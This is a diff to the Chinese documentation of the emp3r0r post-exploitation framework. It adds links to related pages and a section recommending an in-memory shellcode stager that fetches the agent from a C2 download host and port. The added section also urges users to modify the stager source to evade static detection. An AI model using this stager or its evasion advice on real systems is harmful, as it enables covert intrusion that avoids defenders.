@@ -11,6 +11,13 @@
 - 跨平台：支持所有 CPU 架构的 Linux，Windows (386/amd64)。
 - 灵活配置：可自定义安装路径、agent 生成和通信方式。
 
+> [!TIP]
+> **探索更多**：
+> - [可自定义传输](Customizable-Transport-(zh‐CN).md)：详细了解 C2 路径和流量整形。
+> - [模块](Modules-(zh‐CN).md)：了解可扩展的模块系统和 Linux BOF 支持。
+> - [Linux Stager](Linux-Stager-(zh‐CN).md)：关于标准和 shellcode stager 的详细指南。
+> - [终端 UI](Terminal-UI-(zh‐CN).md)：掌握 emp3r0r 控制台。
+
 ---
 
 ## 安装
@@ -117,6 +124,22 @@ generate --type linux_executable --arch amd64 \
 - 可按需叠加 `--proxy`、`--cdn`、`--kcp` 等；更多见 `generate -h`。
 
 生成的 agent 二进制保存在 `~/.emp3r0r`（默认工作区）。
+
+### 3. 推荐执行方式：Shellcode Stager
+
+在 Linux 目标上，强烈建议使用 **`shellcode_stager`** 以获得最佳隐蔽性。它完全在内存中加载 agent，避免留下磁盘痕迹。
+
+**关键建议**：强烈建议用户在编译前**修改 stager 源代码**（位于 `core/modules/stager/` 和 `core/modules/shellcode_stager/`），以自定义行为并规避静态特征。
+
+```bash
+# 在 emp3r0r 控制台中
+use shellcode_stager
+set DOWNLOAD_HOST your.c2.ip
+set DOWNLOAD_PORT 8080
+run
+```
+
+有关使用和自定义 stager 的详细说明，请参阅 [Linux Stager](Linux-Stager-(zh‐CN).md) 页面。
 
 ---
 
